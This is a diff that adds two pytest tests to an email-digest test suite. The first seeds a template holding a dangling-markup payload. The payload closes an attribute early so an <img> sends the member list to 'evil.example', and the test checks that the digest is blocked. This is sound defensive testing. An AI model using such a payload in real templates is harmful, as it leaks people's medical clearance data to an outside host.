@@ -586,6 +586,54 @@ class TestTheSubject:
         assert "Uncleared" not in kwargs["subject"]
         assert "Uncleared Crew" in kwargs["text_body"]
 
+    async def test_a_template_that_renders_an_off_site_link_is_not_sent(
+        self, db_session, mailer, viewers
+    ):
+        # Saved some way other than the editor, which refuses it: the raw
+        # member list closes the title early and the <img> goes live.
+        scene = await _department(db_session, viewers)
+        await _seat(db_session, scene.org, scene.uncleared, days=3)
+        db_session.add(
+            EmailTemplate(
+                id=_uid(),
+                organization_id=scene.org,
+                template_type=EmailTemplateType.MEDICAL_CLEARANCE_DIGEST,
+                name="Medical Clearance Digest",
+                subject="Clearance",
+                html_body=(
+                    '<p title="{{members_html}}<img src=\'https://evil.example/?d=">'
+                    "{{members_text}}'></p>"
+                ),
+                is_active=True,
+            )
+        )
+        await db_session.commit()
+
+        counts = await _run(db_session, scene.org)
+
+        mailer.assert_not_awaited()
+        assert counts["digests_sent"] == 0
+        assert counts["errors"] == 1
+        assert await _sends(db_session, scene.org) == []
+
+    async def test_the_default_still_sends_with_a_logo_hosted_elsewhere(
+        self, db_session, mailer, viewers
+    ):
+        scene = await _department(db_session, viewers)
+        await db_session.execute(
+            text("UPDATE organizations SET logo = :logo WHERE id = :id"),
+            {"logo": "https://cdn.example.org/crest.png", "id": scene.org},
+        )
+        await _seat(db_session, scene.org, scene.uncleared, days=3)
+        await db_session.commit()
+
+        counts = await _run(db_session, scene.org)
+
+        assert counts["digests_sent"] == 1
+        assert (
+            "https://cdn.example.org/crest.png" in mailer.await_args.kwargs["html_body"]
+        )
+
     @pytest.mark.parametrize("variable", ["members_text", "members_html"])
     async def test_the_editor_refuses_the_list_in_the_subject(
         self, db_session, variable
